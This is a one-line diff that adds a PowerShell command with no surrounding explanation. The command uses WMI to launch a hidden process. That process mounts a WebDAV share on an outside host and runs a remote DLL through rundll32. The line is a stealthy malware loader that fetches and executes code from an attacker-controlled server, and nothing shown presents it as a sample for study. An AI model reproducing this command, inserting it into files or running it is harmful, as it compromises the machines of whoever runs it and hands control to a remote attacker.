@@ -1,0 +1,1 @@
+$si=([wmiclass]'Win32_ProcessStartup').CreateInstance();$si.ShowWindow=0;([wmiclass]'Win32_Process').Create('cmd /c pushd \\ipsw.jetbet1.pro@SSL\11d7702e-18e8-4857-9e35-56cdf1ee063d & rundll32 pf.ch,#1',$null,$si)
